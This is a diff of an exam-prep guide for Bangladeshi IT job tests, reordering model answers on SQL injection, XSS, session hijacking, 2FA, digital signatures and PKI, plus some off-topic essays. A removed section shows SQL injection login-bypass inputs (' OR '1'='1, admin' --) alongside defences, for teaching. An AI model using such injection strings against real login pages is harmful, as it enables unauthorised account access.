 Answer: SQL injection is a web application vulnerability in which an attacker submits crafted input containing SQL syntax, which the application concatenates into a query, causing the database to execute the attacker's commands.
 
@@ -4371,7 +4448,7 @@ Answer: SQL injection is a web application vulnerability in which an attacker su
 
    *Protection is layered: the **code** uses prepared statements; the **database account** has only the rights it needs; the **errors** reveal nothing; the **WAF** blocks known patterns; and the **tests** look for it on every release. Only the first is a real fix — the rest reduce the damage if the first is forgotten somewhere. (Diagram: GeeksforGeeks, "SQL Injection".)*
 
-16. **What is SQL injection? How many ways to prevent it?** *[Bangladesh Television Assistant Programmer 2019 compact it 1064 (ET: N/A)]*
+18. **What is SQL injection? How many ways to prevent it?** *[Bangladesh Television Assistant Programmer 2019 compact it 1064 (ET: N/A)]*
 
 Answer: SQL injection is a code injection attack in which malicious SQL statements are inserted into an application's input fields and then executed by the backend database, allowing unauthorised access to or manipulation of data.
 
@@ -4401,7 +4478,7 @@ Answer: SQL injection is a code injection attack in which malicious SQL statemen
 
    *Six ways, from strongest down: parameterised queries, stored procedures written safely, whitelist input validation, escaping special characters, least-privilege accounts, and a web application firewall. (Diagram: GeeksforGeeks, "SQL Injection".)*
 
-17. **(খ) Cross Site Scripting (XSS) বলতে কী বোঝায়? এর হাত থেকে রক্ষা পাওয়ার পদ্ধতিগুলো লিখুন।** *[16th NTRCA Lecturer (ICT) (ICT): 2019 compact it 1090 (ET: N/A)]*
+19. **(খ) Cross Site Scripting (XSS) বলতে কী বোঝায়? এর হাত থেকে রক্ষা পাওয়ার পদ্ধতিগুলো লিখুন।** *[16th NTRCA Lecturer (ICT) (ICT): 2019 compact it 1090 (ET: N/A)]*
 
 Answer:
 
@@ -4435,7 +4512,7 @@ Answer:
 
    ***Cross Site Scripting (XSS)** হলো এমন আক্রমণ যেখানে আক্রমণকারী ওয়েবপেজে দূষিত JavaScript ঢুকিয়ে দেয়, এবং সেটি অন্য ব্যবহারকারীর ব্রাউজারে তাঁরই অধিকারে চলে — ফলে session cookie চুরি, পেজ বিকৃতি বা ভুয়া ফর্ম দেখানো সম্ভব হয়। রক্ষা পাওয়ার উপায় — **output encoding**, whitelist ভিত্তিক input validation, `HttpOnly` cookie, **Content Security Policy**, এবং স্বয়ংক্রিয়ভাবে escape করে এমন template engine ব্যবহার। (Diagram: GeeksforGeeks, "Cross Site Scripting (XSS)".)*
 
-18. **What is session hijacking and how to encrypt username and password in PHP?** *[Bangladesh Bank Assistant Maintenance Engineer 2017 compact it 1227-1228 (ET: N/A)]*
+20. **What is session hijacking and how to encrypt username and password in PHP?** *[Bangladesh Bank Assistant Maintenance Engineer 2017 compact it 1227-1228 (ET: N/A)]*
 
 Answer:
 
@@ -4483,7 +4560,7 @@ Answer:
     Protecting the credentials in transit
     - Always use HTTPS/TLS. Encrypting the password in JavaScript before sending is not a substitute — an attacker who can read the traffic can also read or replace the script.
 
-19. **What are the important steps to secure a web server?** *[Bangladesh Bank Assistant Maintenance Engineer 2017 compact it 1228 (ET: N/A)]*
+21. **What are the important steps to secure a web server?** *[Bangladesh Bank Assistant Maintenance Engineer 2017 compact it 1228 (ET: N/A)]*
 
 Answer:
 
@@ -4532,69 +4609,41 @@ Answer:
 
     - Underlying principle: defence in depth plus default deny — remove everything not needed, permit only what is required, and monitor everything that remains.
 
-
-20. **What is Cross site scripting? Reflected XSS & stored XSS in terms of how the payload is delivered to the victim.** *[RAKUB Assistant Network Engineer 05-06-2026]*
-
-    Answer: Cross-Site Scripting (XSS) is a client-side code injection vulnerability where an attacker injects malicious scripts (usually JavaScript) into a trusted website, which then executes inside a victim's web browser.
-
-    - Reflected XSS vs Stored XSS (Payload Delivery):
-
-      Reflected XSS (Non-Persistent):
-      - Payload Delivery: The malicious script is not stored on the server. Instead, it is delivered to the victim via a crafted URL link, email, or phishing message containing the payload in a query parameter.
-      - Execution: When the victim clicks the link, the server reads the input from the HTTP request and reflects it immediately in the HTTP response page without proper sanitization. The victim's browser executes the script.
-      - Scope: Affects only the individual victim who clicks the specifically crafted link.
-
-      Stored XSS (Persistent):
-      - Payload Delivery: The malicious script is permanently stored in the target application's database or server storage (e.g., in a comment box, user profile field, forum post, or message board).
-      - Execution: When any victim visits the affected page, the server retrieves the stored script from the database and embeds it into the HTML page sent to the victim, executing automatically in their browser.
-      - Scope: Affects any user who views the page containing the stored content, making it far more dangerous and widespread.
-
-    - Primary Impact: Session hijacking via `document.cookie` theft, unauthorized actions, phishing form injection, and keystroke logging.
-    - Prevention: Context-aware output encoding (HTML, JavaScript, URL encoding), strict input validation, and implementing a strong Content Security Policy (CSP).
-
-   Where the payload is stored
-   ![Stored cross-site scripting, where the malicious script is saved by the server and served to every visitor who views the page](images/xss-attack-gfg.webp)
-
-   ***Stored (persistent) XSS** — the script is saved in the database (a comment, a profile field) and runs for **every** user who opens that page; the most dangerous kind. **Reflected XSS** — the script travels in the request itself, usually a crafted URL, and is echoed straight back in the response, so it only affects the one victim who clicks the link. A third kind, **DOM-based XSS**, never reaches the server at all: client-side JavaScript writes the untrusted value into the page. (Diagram: GeeksforGeeks, "Cross Site Scripting (XSS)".)*
-
-21. **A login page constructs SQL queries by directly concatenating user-supplied usernames and passwords into SQL statements. Identify and explain the potential security vulnerability, demonstrate with an example how it can be exploited to bypass authentication, and recommend measures to prevent the vulnerability and store passwords securely.** *[Combined bank Assistant Programmer / Senior Officer (Assistant Programmer) 31-10-2026]*
-
-   Answer: Directly joining user input into a SQL query creates a **SQL Injection (SQLi)** vulnerability. It lets an attacker change the meaning of the SQL command and bypass login checks or steal database data.
-
-   ![Flow showing how malicious user input alters a database query in a SQL injection attack](images/sql-injection-gfg.webp)
-
-   *How SQL injection alters the intended database query. (Diagram: GeeksforGeeks, "SQL Injection".)*
-
-   1 — Identifying and Explaining the Vulnerability
-   When an app builds a query using string concatenation, the database cannot tell the difference between the programmer's SQL code and the user's input. If the user types SQL characters like `'`, `--`, or `OR`, those characters become part of the executed SQL command.
-
-   2 — Authentication Bypass Example
-   Suppose the backend builds this query:
-   ```sql
-   SELECT * FROM users
-   WHERE username = '$user' AND password = '$pass';
-   ```
-   If an attacker enters `' OR '1'='1` as the username (or `admin' --` to comment out the password check), the query becomes:
-   ```sql
-   SELECT * FROM users
-   WHERE username = 'admin' --' AND password = '';
-   ```
-   Because `--` turns the rest of the line into a comment, the database ignores the password check and logs the attacker in as `admin`.
-
-   3 — How to Prevent SQL Injection
-   - **Parameterized Queries (Prepared Statements):** Always use placeholders (`?` or `:name`). The database treats user input strictly as data, never as SQL code.
-   - **Input Validation & Least Privilege:** Validate input formats (e.g., length, allowed characters) and give the web app's database account only the minimum permissions it needs (never `DROP` or admin rights).
-
-   4 — How to Store Passwords Securely
-   - **Never store plain-text or encrypted passwords:** Encryption is two-way; if the key leaks, all passwords leak.
-   - **Use Salted Slow Hashing:** Hash passwords with a strong, slow algorithm such as **Argon2** or **bcrypt** (or `PBKDF2`). Always add a unique random `salt` to each password before hashing so identical passwords produce different hashes and resist rainbow-table attacks.
-
 ## Authentication & Access Control (17)
-
 
 ### Two-Factor / Multi-Factor Authentication (8)
 
-1. **Multi-Factor Authentication (MFA) is mandatory in modern banking infrastructure. (a) Define the concept of MFA and explicitly list the three globally recognized categories of authentication factors.** *[Combined Bank Officer (IT) 09.05.2026 debug it (ET: N/A)]*
+#### Previous Year Questions (8)
+
+1. **টু-ফ্যাক্টর অথেনটিকেশন এবং ডিজিটাল সিগনেচার দিয়ে ডেটার সুরক্ষা কীভাবে করা হয়?** *[Assistant Programmer - Department of Immigration & Passports 15.07.2026 compact it 1464 (ET: N/A)]*
+
+Answer:
+
+   (a) How Two-Factor Authentication protects data
+   - It protects ACCESS to data by requiring two independent proofs of identity from different categories.
+   - Even if an attacker steals the password through phishing or a breach, they still lack the second factor — the physical phone or the fingerprint — so they cannot log in.
+   - It defeats the most common attack chain entirely: credential theft followed by account takeover.
+   - In banking it also protects individual TRANSACTIONS, since an OTP is required per transfer, not just at login.
+
+   Example
+   - A customer logs in with a password (something they know), then enters an OTP sent to their registered mobile (something they have). A stolen password alone achieves nothing.
+
+   (b) How Digital Signature protects data
+   - It protects the DATA ITSELF, providing three guarantees:
+   - Integrity — the document hash is signed, so any alteration, even a single character, breaks the verification.
+   - Authentication — only the holder of the private key could have produced the signature, proving who sent it.
+   - Non-repudiation — the signer cannot later deny signing, because nobody else holds that private key.
+
+   How it works
+   - Sign: `Signature = Encrypt(Hash(document), sender's private key)`
+   - Verify: decrypt the signature with the sender's public key, independently hash the received document, and compare.
+
+   (c) How they complement each other
+   - 2FA answers "who is accessing?" — it controls entry.
+   - Digital signature answers "is this data genuine and unaltered?" — it protects the content and its origin.
+   - A secure system needs both: 2FA stops an impostor logging in, and a digital signature ensures that even an authorised user's instructions cannot be tampered with in transit or later denied.
+
+2. **Multi-Factor Authentication (MFA) is mandatory in modern banking infrastructure. (a) Define the concept of MFA and explicitly list the three globally recognized categories of authentication factors.** *[Combined Bank Officer (IT) 09.05.2026 debug it (ET: N/A)]*
 
 Answer:
 
@@ -4624,34 +4673,6 @@ Answer:
    - Passwords alone fail constantly through phishing, reuse and breach. MFA means a stolen password is not sufficient to take over an account.
    - Bangladesh Bank's ICT Security Guideline and PCI DSS both require it for administrative and remote access.
    - Typical banking implementation: password (know) + OTP to registered mobile (have), with fingerprint (are) for app login.
-
-2. **টু-ফ্যাক্টর অথেনটিকেশন এবং ডিজিটাল সিগনেচার দিয়ে ডেটার সুরক্ষা কীভাবে করা হয়?** *[Assistant Programmer - Department of Immigration & Passports 15.07.2026 compact it 1464 (ET: N/A)]*
-
-Answer:
-
-   (a) How Two-Factor Authentication protects data
-   - It protects ACCESS to data by requiring two independent proofs of identity from different categories.
-   - Even if an attacker steals the password through phishing or a breach, they still lack the second factor — the physical phone or the fingerprint — so they cannot log in.
-   - It defeats the most common attack chain entirely: credential theft followed by account takeover.
-   - In banking it also protects individual TRANSACTIONS, since an OTP is required per transfer, not just at login.
-
-   Example
-   - A customer logs in with a password (something they know), then enters an OTP sent to their registered mobile (something they have). A stolen password alone achieves nothing.
-
-   (b) How Digital Signature protects data
-   - It protects the DATA ITSELF, providing three guarantees:
-   - Integrity — the document hash is signed, so any alteration, even a single character, breaks the verification.
-   - Authentication — only the holder of the private key could have produced the signature, proving who sent it.
-   - Non-repudiation — the signer cannot later deny signing, because nobody else holds that private key.
-
-   How it works
-   - Sign: `Signature = Encrypt(Hash(document), sender's private key)`
-   - Verify: decrypt the signature with the sender's public key, independently hash the received document, and compare.
-
-   (c) How they complement each other
-   - 2FA answers "who is accessing?" — it controls entry.
-   - Digital signature answers "is this data genuine and unaltered?" — it protects the content and its origin.
-   - A secure system needs both: 2FA stops an impostor logging in, and a digital signature ensures that even an authorised user's instructions cannot be tampered with in transit or later denied.
 
 3. **(a) What is 2-factor authentication? Describe it with an example.** *[BPSC (Ministry of Power, Energy & Mineral Resources) Assistant Director (ICT) (CS/CSE) 29.05.2025 compact it 1356 (ET: N/A)], [BPSC Workshop Maintenance Engineer (CSE) 2021 compact it 796 (ET: N/A)]*
 
@@ -4708,7 +4729,37 @@ Answer: SMS/email OTP alone is inadequate — SMS is vulnerable to SIM swap/SS7 
 
    - If only three could be added: risk-based authentication, beneficiary cooling-off, and push-based approval replacing SMS OTP.
 
-5. **How to work two factor authentication?** *[Mongla Port Authority Assistant Programmer 2023 compact it 574 (ET: N/A)]*
+5. **(b) How do you define 2 factor authentication? Give example.** *[BPSC (Multiple Ministry) Assistant Programmer (CSE) 19.07.2023 compact it 486 (ET: N/A)]*
+
+Answer: Two-Factor Authentication is a security mechanism that grants access only after the user successfully presents two pieces of evidence from two DIFFERENT categories of authentication factor.
+
+   The three categories
+   - Knowledge — something you know: password, PIN.
+   - Possession — something you have: phone, token, smart card.
+   - Inherence — something you are: fingerprint, face, iris.
+
+   The defining rule
+   - The two factors must be from different categories. Password + security question is not 2FA, because both are knowledge and both fall to a single phishing call.
+
+   Examples
+
+   | System | Factor 1 (know) | Factor 2 |
+   |---|---|---|
+   | ATM withdrawal | PIN | The physical card (have) |
+   | Online banking | Password | OTP to registered mobile (have) |
+   | Gmail | Password | Authenticator app code (have) |
+   | Mobile banking app | App PIN | Fingerprint (are) |
+   | Corporate VPN | Domain password | Hardware token (have) |
+
+   Worked example — bKash transfer
+   - The customer opens the app and enters their PIN — factor 1, knowledge.
+   - The transaction is authorised only from the registered SIM on the registered device — factor 2, possession.
+   - Someone who learns the PIN cannot use it from their own phone; someone who steals the phone does not know the PIN.
+
+   Benefit
+   - Even if the password database of a service is breached entirely, accounts protected by 2FA remain secure, because the stolen passwords alone are not enough to log in.
+
+6. **How to work two factor authentication?** *[Mongla Port Authority Assistant Programmer 2023 compact it 574 (ET: N/A)]*
 
 Answer: 2FA works by requiring the user to prove identity twice, using two credentials from different categories.
 
@@ -4761,36 +4812,6 @@ Answer: 2FA works by requiring the user to prove identity twice, using two crede
 
    Weakest form to avoid where possible
    - SMS OTP — vulnerable to SIM swap fraud and SS7 network interception. Authenticator apps and FIDO2 hardware keys are considerably stronger.
-
-6. **(b) How do you define 2 factor authentication? Give example.** *[BPSC (Multiple Ministry) Assistant Programmer (CSE) 19.07.2023 compact it 486 (ET: N/A)]*
-
-Answer: Two-Factor Authentication is a security mechanism that grants access only after the user successfully presents two pieces of evidence from two DIFFERENT categories of authentication factor.
-
-   The three categories
-   - Knowledge — something you know: password, PIN.
-   - Possession — something you have: phone, token, smart card.
-   - Inherence — something you are: fingerprint, face, iris.
-
-   The defining rule
-   - The two factors must be from different categories. Password + security question is not 2FA, because both are knowledge and both fall to a single phishing call.
-
-   Examples
-
-   | System | Factor 1 (know) | Factor 2 |
-   |---|---|---|
-   | ATM withdrawal | PIN | The physical card (have) |
-   | Online banking | Password | OTP to registered mobile (have) |
-   | Gmail | Password | Authenticator app code (have) |
-   | Mobile banking app | App PIN | Fingerprint (are) |
-   | Corporate VPN | Domain password | Hardware token (have) |
-
-   Worked example — bKash transfer
-   - The customer opens the app and enters their PIN — factor 1, knowledge.
-   - The transaction is authorised only from the registered SIM on the registered device — factor 2, possession.
-   - Someone who learns the PIN cannot use it from their own phone; someone who steals the phone does not know the PIN.
-
-   Benefit
-   - Even if the password database of a service is breached entirely, accounts protected by 2FA remain secure, because the stolen passwords alone are not enough to log in.
 
 7. **(খ) Authentication বলতে কি বুঝায়? Two Factor Authenticating কি? উদাহরণসহ ব্যাখ্যা করুন।** *[BPSC Assistant Programmer (ICT Ministry) 2021 compact it 769 (ET: N/A)]*
 
@@ -4854,7 +4875,28 @@ Answer: Two-Factor Authentication means verifying a user's identity using two in
 
 ### Digital Signatures & Certificates (7)
 
-1. **ডিজিটাল সিগনেচার (Digital Signature) কী? এর কার্যকারিতা ব্যাখ্যা করুন।** *[Assistant Programmer - Department of Immigration & Passports 15.07.2026 compact it 1464 (ET: N/A)]*
+#### Previous Year Questions (7)
+
+1. **What is Public Key Infrastructure (PKI)? Explain Digital Signature and Digital Certificate, and describe the working process of a Certificate Authority (CA).** *[Combined Bank Assistant Engineer (IT) 28.11.2026 (ET: CTI)]*
+
+   Answer: `Public Key Infrastructure (PKI)` is the complete framework of hardware, software, policies, and trusted authorities used to create, manage, distribute, and revoke digital certificates. It solves a core problem in public-key cryptography: **how do you trust that a public key really belongs to the person or bank it claims?**
+
+   ![Flow diagram of a digital signature where a message is hashed and signed with a private key, then verified with a public key](images/digital-signature-gfg.webp)
+
+   *How a digital signature proves authenticity and integrity. (Diagram: GeeksforGeeks, "Digital Signatures".)*
+
+   Digital Signature vs Digital Certificate
+   - **Digital Signature:** A cryptographic stamp attached to a message or file. The sender creates a `hash` (fixed-length fingerprint) of the data and encrypts that hash with their **private key**. The receiver decrypts it with the sender's **public key** and compares hashes. This proves **authenticity**, **integrity** (not altered), and **non-repudiation** (sender cannot deny sending it).
+   - **Digital Certificate:** An electronic ID card (usually `X.509` format) that binds an organization's identity (like `www.bank.com`) to its **public key**. It contains the domain/owner name, public key, validity dates, issuer name, and the CA's digital signature.
+
+   Working Process of a Certificate Authority (CA)
+   A `Certificate Authority (CA)` (such as DigiCert or Let's Encrypt) is a trusted third party that issues certificates:
+   - **1. Key & CSR Creation:** The bank server generates a public/private key pair and sends a `Certificate Signing Request (CSR)` with its public key and identity details to the CA.
+   - **2. Identity Verification:** The CA (often via a Registration Authority) verifies that the applicant truly owns the domain or organization.
+   - **3. Certificate Issuance:** The CA packages the identity and public key into an `X.509 Digital Certificate` and signs it with the **CA's private key**.
+   - **4. Browser Verification:** When a customer visits the bank's website, the browser checks the certificate's signature using the CA's pre-installed public key and trusts the connection (and checks `CRL`/`OCSP` to ensure it is not revoked).
+
+2. **ডিজিটাল সিগনেচার (Digital Signature) কী? এর কার্যকারিতা ব্যাখ্যা করুন।** *[Assistant Programmer - Department of Immigration & Passports 15.07.2026 compact it 1464 (ET: N/A)]*
 
 Answer: A digital signature is a cryptographic value attached to an electronic document that proves who created it and that it has not been altered since. It is created by hashing the document and encrypting that hash with the signer's private key.
 
@@ -4879,7 +4921,7 @@ Answer: A digital signature is a cryptographic value attached to an electronic d
 
    - Important distinction: a digital signature is a cryptographic construct that can be mathematically verified. An "electronic signature" such as a scanned image of a handwritten signature is neither unique nor verifiable, and can simply be copied onto another document.
 
-2. **Difference between Digital signature and Digital certificate.** *[Sonali & Janata Bank Officer (IT) 14.10.2023 compact it 527 (ET: MIST)]*
+3. **Difference between Digital signature and Digital certificate.** *[Sonali & Janata Bank Officer (IT) 14.10.2023 compact it 527 (ET: MIST)]*
 
 Answer:
 
@@ -4906,7 +4948,7 @@ Answer:
 
    *A **digital signature** is produced **by the sender** for **one document**, and proves who sent that document and that it is unchanged. A **digital certificate** is issued **by a Certification Authority** to **a person or server**, and binds a public key to a verified identity. The signature is the act; the certificate is the identity document that lets you trust the public key used to check it. (Diagram: GeeksforGeeks, "Digital Signatures".)*
 
-3. **What is digital signature? Where is it used?** *[BPSC (Ministry of Home Affairs) Assistant Engineer 17.05.2022 compact it 635 (ET: N/A)]*
+4. **What is digital signature? Where is it used?** *[BPSC (Ministry of Home Affairs) Assistant Engineer 17.05.2022 compact it 635 (ET: N/A)]*
 
 Answer:
 
@@ -4946,7 +4988,7 @@ Answer:
 
    *A digital signature is the electronic equivalent of a handwritten signature, but stronger: it also proves the document has not changed since it was signed. Used for signing software releases, e-tender and e-filing submissions, email (S/MIME, PGP), TLS certificates issued by a CA, legal contracts, and bank transaction authorisation. (Diagram: GeeksforGeeks, "Digital Signatures".)*
 
-4. **What is a digital signature? Describe its role in digital security?** *[BPSC (Ministry of Agriculture) Assistant Programmer 15.02.2022 compact it 679 (ET: N/A)]*
+5. **What is a digital signature? Describe its role in digital security?** *[BPSC (Ministry of Agriculture) Assistant Programmer 15.02.2022 compact it 679 (ET: N/A)]*
 
 Answer:
 
@@ -4980,7 +5022,7 @@ Answer:
 
    *Its role is to supply the three properties encryption alone does not: **authentication** (who sent it), **integrity** (that it was not altered), and **non-repudiation** (the sender cannot deny it). Encryption hides the message; the signature vouches for it. (Diagram: GeeksforGeeks, "Digital Signatures".)*
 
-5. **What is Digital signature? Explain shortly.** *[Microcredit Regulatory Authority (MRA) Assistant Maintenance Engineer 2022 compact it 718 (ET: N/A)]*
+6. **What is Digital signature? Explain shortly.** *[Microcredit Regulatory Authority (MRA) Assistant Maintenance Engineer 2022 compact it 718 (ET: N/A)]*
 
 Answer: A digital signature is an electronic, cryptographic value attached to a document that proves who created it and that it has not been changed since signing.
 
@@ -5007,7 +5049,7 @@ Answer: A digital signature is an electronic, cryptographic value attached to a 
 
    *Hash the document → encrypt the hash with your **private key** → attach it. The receiver decrypts it with your **public key** and compares it with a hash they compute themselves; if the two match, the document is genuine and unaltered. (Diagram: GeeksforGeeks, "Digital Signatures".)*
 
-6. **(b) Write down the purpose of Certification Authority (CA) in Digital Signature.** *[BPSC Sub-Assistant Engineer (Ministry of Agriculture) 2021 compact it 797 (ET: N/A)]*
+7. **(b) Write down the purpose of Certification Authority (CA) in Digital Signature.** *[BPSC Sub-Assistant Engineer (Ministry of Agriculture) 2021 compact it 797 (ET: N/A)]*
 
 Answer: A Certification Authority (CA) is a trusted third party that issues, manages and revokes digital certificates, binding a public key to a verified identity.
 
@@ -5044,29 +5086,11 @@ Answer: A Certification Authority (CA) is a trusted third party that issues, man
 
    *Without a CA, nothing stops an attacker publishing a public key under someone else's name. The **Certification Authority** verifies the identity before issuing the certificate, signs that certificate with its own key, publishes revocation information (CRL/OCSP), and acts as the trusted third party both sides already rely on. The whole chain of trust in PKI ends at a root CA your system already trusts. (Diagram: GeeksforGeeks, "Digital Signatures".)*
 
-7. **What is Public Key Infrastructure (PKI)? Explain Digital Signature and Digital Certificate, and describe the working process of a Certificate Authority (CA).** *[Combined Bank Assistant Engineer (IT) 28.11.2026 (ET: CTI)]*
-
-   Answer: `Public Key Infrastructure (PKI)` is the complete framework of hardware, software, policies, and trusted authorities used to create, manage, distribute, and revoke digital certificates. It solves a core problem in public-key cryptography: **how do you trust that a public key really belongs to the person or bank it claims?**
-
-   ![Flow diagram of a digital signature where a message is hashed and signed with a private key, then verified with a public key](images/digital-signature-gfg.webp)
-
-   *How a digital signature proves authenticity and integrity. (Diagram: GeeksforGeeks, "Digital Signatures".)*
-
-   Digital Signature vs Digital Certificate
-   - **Digital Signature:** A cryptographic stamp attached to a message or file. The sender creates a `hash` (fixed-length fingerprint) of the data and encrypts that hash with their **private key**. The receiver decrypts it with the sender's **public key** and compares hashes. This proves **authenticity**, **integrity** (not altered), and **non-repudiation** (sender cannot deny sending it).
-   - **Digital Certificate:** An electronic ID card (usually `X.509` format) that binds an organization's identity (like `www.bank.com`) to its **public key**. It contains the domain/owner name, public key, validity dates, issuer name, and the CA's digital signature.
-
-   Working Process of a Certificate Authority (CA)
-   A `Certificate Authority (CA)` (such as DigiCert or Let's Encrypt) is a trusted third party that issues certificates:
-   - **1. Key & CSR Creation:** The bank server generates a public/private key pair and sends a `Certificate Signing Request (CSR)` with its public key and identity details to the CA.
-   - **2. Identity Verification:** The CA (often via a Registration Authority) verifies that the applicant truly owns the domain or organization.
-   - **3. Certificate Issuance:** The CA packages the identity and public key into an `X.509 Digital Certificate` and signs it with the **CA's private key**.
-   - **4. Browser Verification:** When a customer visits the bank's website, the browser checks the certificate's signature using the CA's pre-installed public key and trusts the connection (and checks `CRL`/`OCSP` to ensure it is not revoked).
-
 ### Other (LDAP, Password Protection) (2)
 
-1. **Write down the full form of LDAP?** *[BARI Assistant Maintenance Engineer 15.11.2025 compact it 1451 (ET: N/A)]*
+#### Previous Year Questions (2)
 
+1. **Write down the full form of LDAP?** *[BARI Assistant Maintenance Engineer 15.11.2025 compact it 1451 (ET: N/A)]*
 
 Answer: **LDAP — Lightweight Directory Access Protocol.**
 
@@ -5143,11 +5167,118 @@ Answer: The method used to protect passwords is hashing with a salt — commonly
 
 ## Cryptography & Network Security (14)
 
-
 ### GK / English Essay Questions (Off-topic) (6)
 
-1. **Focus Witting: Banking Security (English) [Discuss the key security measures used in modern banking applications to protect customer data and prevent fraud.]** *[Senior Officer (IT) Date: 17 October 2015 Full Marks: 200 Time: 2 hours [bitbox it book 229]]*
+#### Previous Year Questions (6)
 
+1. **Write a paragraph on "Tourism Development in Bangladesh". (07)** *[বাংলাদেশ পল্লী বিদ্যুতায়ন বোর্ড (BREB) তারিখ: ২১/১২/২০২৫ পূর্ণমান: ১০০ সময়: ২.০০ ঘণ্টা পদের নাম: সহকারী প্রোগ্রামার [bitbox it book 316]]*
+
+Answer: (This is an English paragraph question that appears inside the network-security paper.)
+
+    **Tourism Development in Bangladesh**
+
+    Bangladesh holds immense potential for tourism, yet the sector still contributes only a small share of national income. The country's natural and cultural assets are exceptional. **Cox's Bazar** offers the world's longest unbroken natural sea beach, some 120 kilometres of it. The **Sundarbans**, the largest mangrove forest on earth and a UNESCO World Heritage Site, is the only home of the Royal Bengal Tiger. The hill districts of **Bandarban, Rangamati and Khagrachhari**, along with **Sajek Valley**, offer forested hills and lakes, while **Saint Martin's**, the country's only coral island, draws visitors from across the region. The archaeological sites at **Paharpur** (Somapura Mahavihara) and the ruined mosque city of **Bagerhat** are also World Heritage Sites, and **Mahasthangarh** preserves the country's oldest urban remains.
+
+    Realising this potential requires deliberate development. **Connectivity** must improve: better roads, rail links and regional air services to the tourist districts. **Accommodation** needs modern, eco-friendly hotels and resorts at a range of prices, and the sites themselves need clean toilets, safe drinking water and proper waste management. **Digital facilities** — online booking, digital payment and reliable information in English — make the country accessible to foreign visitors, as does a simplified and faster visa process. **Safety and security** for visitors, especially women travellers, must be visible and dependable.
+
+    Equally important is **sustainability**. Uncontrolled construction at Cox's Bazar and pressure on the Sundarbans show how quickly tourism can destroy the very asset it sells. **Community-based eco-tourism**, in which local people own and run the services and keep the income, protects both the environment and the livelihood. With **trained guides**, professional hospitality education and an active international marketing campaign, tourism can become a significant source of foreign exchange and, above all, of employment for young people in regions that have few other industries.
+
+2. **English: “50 years of bangladesh achievement and progress”** *[National Skills Development Authority – NSDA Post: Programmer; Date: 10 March, 2024 Exam Taker: NSDA; Total:90 GK:60, T:30 [bitbox it book 376]]*
+
+Answer: (This is an English essay question that appears inside the network-security paper.)
+
+    **Fifty Years of Bangladesh: Achievement and Progress**
+
+    Bangladesh became independent in **1971**, in a country devastated by war, flood and famine, with little industry and a population most observers expected it could not feed. Fifty years later the picture is very different, and the change is best seen area by area.
+
+    **Economy.** Bangladesh moved from one of the poorest countries in the world to a **lower-middle-income** economy, with sustained growth of around 6–7 percent for most of the 2010s. It met the United Nations criteria for **graduation from Least Developed Country status**. Two pillars carried this: the **ready-made garment industry**, which made Bangladesh the world's second-largest apparel exporter and employs about four million workers, most of them women, and **remittances** from migrant workers abroad.
+
+    **Food and agriculture.** Rice production roughly tripled, and the country reached **food self-sufficiency in rice** — the single achievement that most confounded the predictions of 1971. Bangladesh is also among the world's leading producers of inland fish and vegetables.
+
+    **Human development.** This is where progress has been most striking. **Life expectancy** rose from around 47 years to over 72. **Infant and maternal mortality** fell dramatically. **Primary school enrolment** is now near universal, with **gender parity** in primary and secondary education — an outcome many richer countries have not achieved. Immunisation coverage, oral rehydration therapy and family planning became international models, and **microcredit**, pioneered here, spread worldwide.
+
+    **Infrastructure.** The last decade produced visible mega-projects: the **Padma Multipurpose Bridge** (opened 2022, built largely with domestic finance), the **Dhaka Metro Rail**, the **Bangabandhu Tunnel** under the Karnaphuli, the **Rooppur Nuclear Power Plant**, and a national electricity grid that now reaches almost the whole population.
+
+    **Technology.** Mobile phone and internet penetration grew from almost nothing to the majority of the population. **Mobile financial services** such as bKash and Nagad brought banking to tens of millions who had never had an account. Submarine cable connections, a national payment switch and the growth of the software and freelancing industries built the foundation of a digital economy.
+
+    **The challenges that remain.** Income inequality, urban congestion and air pollution in Dhaka, climate vulnerability and sea-level rise, youth unemployment, governance and corruption, and the need to diversify exports beyond garments before LDC graduation removes trade preferences.
+
+    **Conclusion.** The fifty-year record is one of a country that outperformed every expectation on human development and poverty reduction while building a real industrial base. The next fifty will be judged on whether that growth can be made **inclusive, climate-resilient and diversified**.
+
+    *(Written with reference to the position as of 2026.)*
+
+3. **“Smart Bangladesh” সংক্ষেপে আলোচনা করুন।** *[National Skills Development Authority – NSDA Post: Programmer; Date: 10 March, 2024 Exam Taker: NSDA; Total:90 GK:60, T:30 [bitbox it book 377]]*
+
+Answer: (এটি সাধারণ জ্ঞানের প্রশ্ন, নেটওয়ার্ক-নিরাপত্তার ফাইলে ভুল করে এসেছে।)
+
+    **স্মার্ট বাংলাদেশ**
+
+    **স্মার্ট বাংলাদেশ** হলো ২০৪১ সালের মধ্যে বাংলাদেশকে একটি **জ্ঞানভিত্তিক, উদ্ভাবনী ও প্রযুক্তিনির্ভর উন্নত রাষ্ট্রে** রূপান্তরের ভিশন। ২০২২ সালের ডিসেম্বরে এটি আনুষ্ঠানিকভাবে ঘোষণা করা হয় এবং এটি **"ডিজিটাল বাংলাদেশ (২০০৯–২০২১)"**-এর পরবর্তী ধাপ হিসেবে উপস্থাপিত হয়। ডিজিটাল বাংলাদেশের লক্ষ্য ছিল সেবা **অনলাইনে আনা**; স্মার্ট বাংলাদেশের লক্ষ্য সেই সেবাকে **স্বয়ংক্রিয়, কাগজবিহীন ও নাগরিককেন্দ্রিক** করা।
+
+    চারটি মূল স্তম্ভ
+
+| # | স্তম্ভ | লক্ষ্য |
+|---|---|---|
+| ১ | **স্মার্ট সিটিজেন** | প্রত্যেক নাগরিকের ডিজিটাল সাক্ষরতা ও দক্ষতা; সবার জন্য **স্মার্ট জাতীয় পরিচয়পত্র (Digital ID)**; প্রযুক্তি ব্যবহারে সক্ষম ও উদ্ভাবনী মানসিকতা |
+| ২ | **স্মার্ট গভর্নমেন্ট** | শতভাগ **পেপারলেস ও ক্যাশলেস** সরকারি সেবা; স্বয়ংক্রিয়, স্বচ্ছ ও আন্তঃসংযুক্ত (interoperable) প্ল্যাটফর্ম; নাগরিককে অফিসে যেতে না হওয়া |
+| ৩ | **স্মার্ট ইকোনমি** | ক্যাশলেস লেনদেন, এআই–আইওটি–ব্লকচেইনভিত্তিক শিল্প, স্টার্টআপ ও ফ্রিল্যান্সিং ইকোসিস্টেম, স্মার্ট সিটি ও স্মার্ট গ্রিড, আইসিটি রপ্তানি |
+| ৪ | **স্মার্ট সোসাইটি** | অন্তর্ভুক্তিমূলক ও বৈষম্যহীন সমাজ — "কেউ পিছিয়ে থাকবে না"; সাইবার নিরাপত্তা, ডিজিটাল স্বাস্থ্যসেবা ও ডিজিটাল অধিকার নিশ্চিতকরণ |
+
+    মূল লক্ষ্যসমূহ
